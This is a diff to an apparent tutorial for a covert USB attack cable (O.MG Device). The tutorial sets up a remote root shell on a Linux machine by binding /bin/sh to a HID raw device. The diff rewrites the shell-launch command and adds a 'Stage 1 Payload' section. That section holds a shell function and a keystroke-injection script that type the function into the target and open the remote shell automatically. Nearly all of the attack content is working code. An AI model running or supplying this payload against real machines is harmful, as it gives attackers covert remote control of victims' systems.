@@ -91,19 +91,10 @@ For this tutorial we'll be using Ubuntu 22.04, all actions need to be preformed 
 - If not already logged in as root do 
   
   `sudo -i`
-- This was tested using `bash 5` or `dash`. In this tutorial we will use `bash 5` and make sure its installed.. Check the verison of `ash` shell installed
-  
-  `bash --version`
-
-  If you do not see:
-  
-  `GNU bash, version 5.2.15(1)-release (x86_64-pc-linux-gnu)` 
-
-  Please refer to your distribution's instructions to install `bash 5`. **Note: `ash` and `sh` shells are not compatible.**
 - Find the HID Device on Linux
   In order to find the HID device run the following command:
   ```bash
-  dmesg|grep -i "D3C0:D34D" |grep hiddev|grep hidraw|tail -n 1|sed -e "s/.*hiddev[0-9],//g" -e "s/:.*//g"
+  dmesg|grep -i "D3C0:D34D" |grep hiddev|grep hidraw|tail -n1|sed -e "s/.*hidraw/hidraw/g" -e "s/:.*//g"
   ```
   
   You should get a result such as:
@@ -117,7 +108,7 @@ For this tutorial we'll be using Ubuntu 22.04, all actions need to be preformed 
 - Launch the shell:
   
   ```bash
-  bash -i 5<>/dev/hidraw3<&5 1>&5 2>&5
+ /bin/sh < /dev/hidraw3 > /dev/hidraw3 2>&1
   ```
 
   This will not return any messages if successful. Now, your Linux device has initiated a Remote Shell via the O.MG Device over USB, and can be accessed by returning to the Linux "Catcher" server.
@@ -140,4 +131,36 @@ root
 ```
 
 ## 6. Automating with a Stage 1 Payload
-<Coming soon>
+
+WORK IN PROGRESS
+ 
+We can turn the separate commands into a simple function expanded out for verbosity:
+
+```bash
+launchstshell(){
+	HIDDEV=$(dmesg|grep -i "D3C0:D34D" |grep hiddev|grep hidraw|tail -n1|sed -e "s/.*hidraw/hidraw/g" -e "s/:.*//g")
+	if [ ! -z "$HIDDEV" ]; then
+		echo "launching shell on /dev/$HIDDEV"
+		/bin/sh < /dev/$HIDDEV > /dev/$HIDDEV 2>&1
+	else 
+		echo "Unable to launch shell, no known device"
+	fi
+}
+```
+
+This can then be taken to a payload:
+
+```
+STRINGLN_BLOCK
+launchstshell(){
+	HIDDEV=$(dmesg|grep -i "D3C0:D34D" |grep hiddev|grep hidraw|tail -n1|sed -e "s/.*hidraw/hidraw/g" -e "s/:.*//g")
+	if [ ! -z "$HIDDEV" ]; then
+		echo "launching shell on /dev/$HIDDEV"
+		/bin/sh < /dev/$HIDDEV > /dev/$HIDDEV 2>&1
+	else 
+		echo "Unable to launch shell, no known device"
+	fi
+}
+STRINGLN launchstshell
+``` 
+
